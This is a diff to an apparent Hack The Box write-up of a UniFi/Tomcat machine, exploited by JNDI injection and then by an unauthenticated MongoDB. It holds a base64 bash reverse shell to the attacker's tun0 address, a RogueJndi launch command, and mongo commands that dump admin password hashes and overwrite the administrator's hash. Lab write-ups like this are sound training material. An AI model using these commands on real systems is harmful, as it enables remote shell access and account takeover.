@@ -38,10 +38,10 @@ nmap <FLAGS> <TARGET_IP>   # [TODO: confirm exact flags used by htb-scaffolder]
 | Port | Service |
 |------|---------|
 | 22 | SSH |
-| 6789 | [TODO: service shown by nmap] |
+| 6789 | `ibm-db2-admin?` (nmap is not sure) |
 | 8080 | HTTP (Tomcat), redirects to 8443 `/manage` |
 | 8443 | HTTPS — nmap labels it `nagios-nsca`, but the `http-title` and the certificate say **UniFi Network** |
-| 8843, 8880 | [TODO: service shown by nmap] |
+| 8843, 8880 | HTTP (Apache Tomcat) |
 
 Lesson here: the service name guessed by nmap can be wrong. The page title and the TLS certificate told the real story.
 
@@ -70,7 +70,7 @@ The target connected back to me. That proves the server processes the JNDI looku
 
 ```bash
 echo 'bash -c bash -i >&/dev/tcp/<TUN0_IP>/4444 0>&1' | base64   # [TODO: confirm exact payload]
-java -jar target/RogueJndi-1.1.jar --command "bash -c {echo,<BASE64>}|{base64,-d}|{bash,-i}" --hostname "<TUN0_IP>"   # [TODO: confirm exact command]
+java -jar target/RogueJndi-1.1.jar --command "bash -c {echo,<BASE64>}|{base64,-d}|{bash,-i}" --hostname "<TUN0_IP>"
 nc -lvnp 4444
 ```
 
@@ -107,7 +107,7 @@ ps aux | grep mongo
 UniFi stores its data in the `ace` database. MongoDB had no authentication, so as `unifi` I could read the `admin` collection:
 
 ```bash
-mongo --port 27117 ace --eval "db.admin.find().forEach(printjson);"   # [TODO: confirm exact command]
+mongo --port 27117 ace --eval "db.admin.find().forEach(printjson);"
 ```
 
 The `administrator` user has its password hash in the `x_shadow` field (`<REDACTED>`).
@@ -120,7 +120,7 @@ mkpasswd -m sha-512 <MY_PASSWORD>
 ```
 
 ```bash
-mongo --port 27117 ace --eval 'db.admin.update({"_id":ObjectId("<ADMIN_ID>")},{$set:{"x_shadow":"<NEW_HASH>"}})'   # [TODO: confirm exact command]
+mongo --port 27117 ace --eval 'db.admin.update({"_id": ObjectId("<ADMIN_ID>")}, {$set:{"x_shadow":"<NEW_HASH>"}})'
 ```
 
 ### From the web panel to root
